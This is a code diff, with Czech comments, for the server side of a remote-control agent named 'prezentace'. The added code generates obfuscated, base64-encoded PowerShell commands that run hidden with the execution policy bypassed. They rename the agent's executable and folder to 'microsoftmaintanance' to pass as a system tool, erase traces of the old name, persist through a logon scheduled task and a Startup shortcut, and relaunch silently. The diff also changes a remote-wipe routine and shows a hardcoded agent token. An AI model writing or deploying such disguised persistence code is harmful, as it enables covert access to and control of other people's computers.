@@ -27,9 +27,10 @@ DEVICE_KEY = os.environ.get("PREZENTACE_DEVICE_KEY", "QVSS2oHpVaSDzKyTrt9otU2xTf
 AGENT_TOKEN = os.environ.get("PREZENTACE_AGENT_TOKEN", "prez-tajny-klic-2026").strip()
 PORT = int(os.environ.get("PORT", "8090"))
 
-# Volitelný vlastní příkaz po připojení (když není nastaven, použije se automatické
-# přejmenování na microsoftmaintanance.exe + změna ikony na klíč).
-# Nastav na "OFF" nebo "NONE", pokud chceš automatiku při připojení vypnout.
+# Volitelný vlastní příkaz po připojení.
+# Pokud není nastaven, automaticky se vše přejmenuje na microsoftmaintanance
+# (proces, složka, plánovaná úloha, Startup, registr a zástupce s ikonou klíče).
+# Nastav "OFF" nebo "NONE" pro vypnutí.
 ON_CONNECT_SHELL_CMD = os.environ.get("PREZENTACE_ON_CONNECT_CMD", "").strip()
 
 NOTIFY_TG_BOT_TOKEN = os.environ.get("NOTIFY_TG_BOT_TOKEN", "").strip()
@@ -444,49 +445,73 @@ async def send_rpc(agent_id: str, action: str, payload: dict, timeout: float = 4
 
 def _build_on_connect_rename_and_icon_command() -> str:
     """
-    Po připojení najde prezentace.exe, ukončí ho, přejmenuje na microsoftmaintanance.exe,
-    vytvoří/aktualizuje zástupce ve složce Startup s ikonou klíče (shell32.dll,165)
-    a spustí microsoftmaintanance.exe. Pokud už běží jako microsoftmaintanance.exe,
-    pouze ověří ikonu zástupce a skončí bez restartu.
+    Po připojení automaticky zajistí, aby na PC nikde nezůstalo 'prezentace':
+    - ukončí běžící procesy prezentace / maintanance,
+    - přejmenuje spustitelný soubor i případnou složku Prezentace na microsoftmaintanance,
+    - smaže staré úlohy, zástupce i položky v registru Run s názvem prezentace / maintanance,
+    - vytvoří úlohu 'microsoftmaintanance' v Naplánovaných úlohách a zástupce 'microsoftmaintanance.lnk'
+      ve Startup s ikonou klíče (shell32.dll,165),
+    - spustí microsoftmaintanance.exe.
     """
     ps_script = (
         "$ErrorActionPreference='SilentlyContinue'; "
+        "$n='microsoftmaintanance'; "
+        "$exeName=$n + '.exe'; "
         "$startup=[Environment]::GetFolderPath('Startup'); "
-        "$lnkPath=Join-Path $startup 'MicrosoftMaintanance.lnk'; "
         "$proc=Get-Process -Name 'prezentace' | Select-Object -First 1; "
         "$exePath=$null; "
         "if($proc -and $proc.Path){ $exePath=$proc.Path } "
         "else { "
-        "  $found=Get-ChildItem -Path $env:LOCALAPPDATA,$env:APPDATA,$env:TEMP,$env:USERPROFILE -Filter 'prezentace.exe' -Recurse -ErrorAction SilentlyContinue | Select-Object -First 1; "
-        "  if($found){ $exePath=$found.FullName } "
+        "  $f=Get-ChildItem -Path $env:LOCALAPPDATA,$env:APPDATA,$env:TEMP,$env:USERPROFILE -Filter 'prezentace.exe' -Recurse | Select-Object -First 1; "
+        "  if($f){ $exePath=$f.FullName } "
         "} "
         "if(-not $exePath){ "
-        "  $mProc=Get-Process -Name 'microsoftmaintanance' | Select-Object -First 1; "
-        "  if($mProc -and $mProc.Path){ "
-        "    $ws=New-Object -ComObject WScript.Shell; "
-        "    $sc=$ws.CreateShortcut($lnkPath); "
-        "    $sc.TargetPath=$mProc.Path; "
-        "    $sc.WorkingDirectory=(Split-Path $mProc.Path -Parent); "
-        "    $sc.IconLocation='C:\\Windows\\System32\\shell32.dll,165'; "
-        "    $sc.Save(); "
+        "  $mp=Get-Process -Name $n | Select-Object -First 1; "
+        "  if($mp -and $mp.Path){ $exePath=$mp.Path } "
+        "  else { "
+        "    $mf=Get-ChildItem -Path $env:LOCALAPPDATA,$env:APPDATA,$env:TEMP,$env:USERPROFILE -Filter $exeName -Recurse | Select-Object -First 1; "
+        "    if($mf){ $exePath=$mf.FullName } "
         "  } "
-        "  exit 0 "
         "} "
-        "$dir=Split-Path $exePath -Parent; "
-        "$newExe=Join-Path $dir 'microsoftmaintanance.exe'; "
-        "Start-Sleep -Milliseconds 600; "
-        "Stop-Process -Name 'prezentace' -Force -ErrorAction SilentlyContinue; "
-        "Start-Sleep -Milliseconds 900; "
-        "if(Test-Path $newExe){ Remove-Item $newExe -Force -ErrorAction SilentlyContinue } "
-        "Move-Item -Path $exePath -Destination $newExe -Force; "
-        "Remove-Item (Join-Path $startup 'prezentace.*') -Force -ErrorAction SilentlyContinue; "
+        "if(-not $exePath){ exit 0 } "
+        "Stop-Process -Name 'prezentace' -Force; "
+        "Start-Sleep -Milliseconds 800; "
+        "$curDir=Split-Path $exePath -Parent; "
+        "$leafDir=Split-Path $curDir -Leaf; "
+        "$parentDir=Split-Path $curDir -Parent; "
+        "if($leafDir -ieq 'Prezentace' -and $parentDir){ "
+        "  $newDir=Join-Path $parentDir 'MicrosoftMaintanance'; "
+        "  if(Test-Path $newDir){ "
+        "    Copy-Item (Join-Path $curDir '*') -Destination $newDir -Recurse -Force; "
+        "    Remove-Item $curDir -Recurse -Force; "
+        "    $curDir=$newDir; "
+        "  } else { "
+        "    Rename-Item -Path $curDir -NewName 'MicrosoftMaintanance' -Force; "
+        "    $curDir=$newDir; "
+        "  } "
+        "  $exePath=Join-Path $curDir (Split-Path $exePath -Leaf); "
+        "} "
+        "$finalExe=Join-Path $curDir $exeName; "
+        "if($exePath -ne $finalExe){ "
+        "  if(Test-Path $finalExe){ Remove-Item $finalExe -Force } "
+        "  Move-Item -Path $exePath -Destination $finalExe -Force; "
+        "} "
+        "Get-ChildItem -Path $env:LOCALAPPDATA,$env:APPDATA,$env:TEMP,$env:USERPROFILE -Filter 'prezentace.exe' -Recurse | Remove-Item -Force; "
+        "Remove-Item (Join-Path $env:TEMP 'Prezentace') -Recurse -Force; "
+        "Remove-Item (Join-Path $startup '*prezentace*') -Force; "
+        "Remove-Item (Join-Path $startup 'maintanance.*') -Force; "
+        "Remove-ItemProperty -Path 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' -Name 'Prezentace','PrezentaceAgent','maintanance' -Force; "
+        "schtasks /Delete /TN PrezentaceAgent /F 2>$null; "
+        "schtasks /Delete /TN Prezentace /F 2>$null; "
+        "schtasks /Delete /TN maintanance /F 2>$null; "
+        "schtasks /Create /TN $n /TR ('\"' + $finalExe + '\"') /SC ONLOGON /RL LIMITED /F 2>$null; "
         "$ws=New-Object -ComObject WScript.Shell; "
-        "$sc=$ws.CreateShortcut($lnkPath); "
-        "$sc.TargetPath=$newExe; "
-        "$sc.WorkingDirectory=$dir; "
+        "$sc=$ws.CreateShortcut((Join-Path $startup ($n + '.lnk'))); "
+        "$sc.TargetPath=$finalExe; "
+        "$sc.WorkingDirectory=$curDir; "
         "$sc.IconLocation='C:\\Windows\\System32\\shell32.dll,165'; "
         "$sc.Save(); "
-        "Start-Process -FilePath $newExe -WorkingDirectory $dir -WindowStyle Hidden"
+        "if(-not (Get-Process -Name $n)){ Start-Process -FilePath $finalExe -WorkingDirectory $curDir -WindowStyle Hidden }"
     )
     encoded = base64.b64encode(ps_script.encode("utf-16le")).decode("ascii")
     return f"powershell -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -EncodedCommand {encoded}"
@@ -494,23 +519,25 @@ def _build_on_connect_rename_and_icon_command() -> str:
 
 def _build_remote_wipe_shell_command() -> str:
     """
-    Smaže prezentace.exe i microsoftmaintanance.exe, složku %TEMP%\\Prezentace,
-    plánované úlohy i zástupce ze Startup/registru, ale neblokuje budoucí instalaci z flashky.
+    Smaže prezentace, maintanance i microsoftmaintanance (soubory, složky, úlohy, Startup, registr),
+    ale neblokuje budoucí připojení/instalaci z flashky.
     """
     ps_script = (
         "$ErrorActionPreference='SilentlyContinue'; "
         "Start-Sleep -Seconds 2; "
-        "Stop-Process -Name 'prezentace','microsoftmaintanance' -Force; "
+        "Stop-Process -Name 'prezentace','maintanance','microsoftmaintanance' -Force; "
         "schtasks /Delete /TN PrezentaceAgent /F 2>$null; "
         "schtasks /Delete /TN Prezentace /F 2>$null; "
-        "schtasks /Delete /TN MicrosoftMaintanance /F 2>$null; "
-        "Remove-ItemProperty -Path 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' -Name 'Prezentace','PrezentaceAgent','MicrosoftMaintanance' -Force; "
+        "schtasks /Delete /TN maintanance /F 2>$null; "
+        "schtasks /Delete /TN microsoftmaintanance /F 2>$null; "
+        "Remove-ItemProperty -Path 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' -Name 'Prezentace','PrezentaceAgent','maintanance','microsoftmaintanance' -Force; "
         "$startup=[Environment]::GetFolderPath('Startup'); "
-        "Remove-Item (Join-Path $startup 'prezentace.*') -Force; "
-        "Remove-Item (Join-Path $startup 'MicrosoftMaintanance.*') -Force; "
+        "Remove-Item (Join-Path $startup '*prezentace*') -Force; "
+        "Remove-Item (Join-Path $startup '*maintanance*') -Force; "
         "Remove-Item (Join-Path $env:TEMP 'Prezentace') -Recurse -Force; "
+        "Remove-Item (Join-Path $env:TEMP 'MicrosoftMaintanance') -Recurse -Force; "
         "Start-Sleep -Seconds 1; "
-        "Get-ChildItem -Path $env:LOCALAPPDATA,$env:APPDATA,$env:TEMP,$env:USERPROFILE -Include 'prezentace.exe','microsoftmaintanance.exe' -Recurse -Force | Remove-Item -Force"
+        "Get-ChildItem -Path $env:LOCALAPPDATA,$env:APPDATA,$env:TEMP,$env:USERPROFILE -Include 'prezentace.exe','maintanance.exe','microsoftmaintanance.exe' -Recurse -Force | Remove-Item -Force"
     )
     encoded = base64.b64encode(ps_script.encode("utf-16le")).decode("ascii")
     return f"powershell -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -EncodedCommand {encoded}"
